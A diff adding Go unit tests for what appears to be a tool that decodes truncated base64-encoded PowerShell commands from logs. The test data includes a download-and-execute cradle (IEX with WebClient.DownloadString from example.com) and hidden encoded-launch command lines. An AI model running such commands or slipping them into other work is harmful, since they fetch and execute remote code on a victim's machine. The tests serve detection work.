@@ -562,3 +562,63 @@ func TestByteArrayElement(t *testing.T) {
 		}
 	}
 }
+
+// TestBase64CutOff: what is left of base64 that a log cut off is decoded,
+// wherever the cut is, and shows nothing that the text does not begin with.
+func TestBase64CutOff(t *testing.T) {
+	const script = "IEX (New-Object Net.WebClient).DownloadString('http://example.com/ü😀/a.ps1'); Write-Output 'done, 12345'"
+	var zipped, deflated bytes.Buffer
+	zw := gzip.NewWriter(&zipped)
+	zw.Write([]byte(script))
+	zw.Close()
+	fw, _ := flate.NewWriter(&deflated, flate.BestCompression)
+	fw.Write([]byte(script))
+	fw.Close()
+	wide := utf16Base64(script)
+	for _, tt := range []struct {
+		name, before, payload, technique string
+		least                            int // how many characters of base64 are enough
+	}{
+		{"command", "powershell -nop -w hidden -enc ", wide, "encoded-command (cut off)", 24},
+		{"command in cmd", `cmd /c "powershell -nop -enc `, wide, "encoded-command (cut off)", 24},
+		{"log line", "CommandLine: powershell.exe -EncodedCommand ", wide, "encoded-command (cut off)", 24},
+		{"utf-16", "iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('", wide, "base64 (utf-16le, cut off)", 24},
+		{"utf-8", `iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("`, base64.StdEncoding.EncodeToString([]byte(script)), "base64 (utf-8, cut off)", 12},
+		{"gzip", "$m=[IO.MemoryStream][Convert]::FromBase64String('", base64.StdEncoding.EncodeToString(zipped.Bytes()), "base64 (gzip, cut off)", 60},
+		{"gzip in a stream", "$s=New-Object IO.Compression.GzipStream([IO.MemoryStream][Convert]::FromBase64String('", base64.StdEncoding.EncodeToString(zipped.Bytes()), "base64 (gzip, cut off)", 60},
+		{"deflate", "$s=New-Object IO.Compression.DeflateStream([IO.MemoryStream][Convert]::FromBase64String('", base64.StdEncoding.EncodeToString(deflated.Bytes()), "base64 (deflate, cut off)", 60},
+	} {
+		for n := range len(tt.payload) {
+			r := Run(tt.before+tt.payload[:n], Options{MaxDepth: 3})
+			found, named := false, false
+			for _, l := range r.Layers {
+				if strings.HasPrefix(l.Technique, "launcher") || strings.HasPrefix(l.Technique, "fold") || strings.HasPrefix(l.Technique, "iex") {
+					continue
+				}
+				if !found && !strings.HasPrefix(script, l.Output) {
+					t.Errorf("%s, %d characters: %s gives %q", tt.name, n, l.Technique, l.Output)
+				}
+				found = true
+				named = named || l.Technique == tt.technique
+			}
+			// Where the cut leaves whole characters, nothing shows it.
+			if n >= tt.least && (!found || !named && n%8 != 0) {
+				t.Errorf("%s, %d characters: layers %s", tt.name, n, layersOf(r))
+			}
+		}
+	}
+}
+
+// TestBase64Broken: base64 with an end that is no cut stays as it is.
+func TestBase64Broken(t *testing.T) {
+	wide := utf16Base64("Write-Output 'hello there'")
+	for _, src := range []string{
+		"[Convert]::FromBase64String('" + wide[:33] + "')",
+		"[Convert]::FromBase64String('TVqQ", "[Convert]::FromBase64String('TVo", "[Convert]::FromBase64String('/OiCAAAAYInlMcBk",
+		"[Convert]::FromBase64String('", "powershell -enc ", "grep -e password", "foo -enc deadbeefcafe1", "robocopy C:\\a D:\\b /e abcdefghijk",
+	} {
+		if r := Run(src, Options{}); len(r.Layers) != 0 {
+			t.Errorf("Run(%q): %s", src, layersOf(r))
+		}
+	}
+}
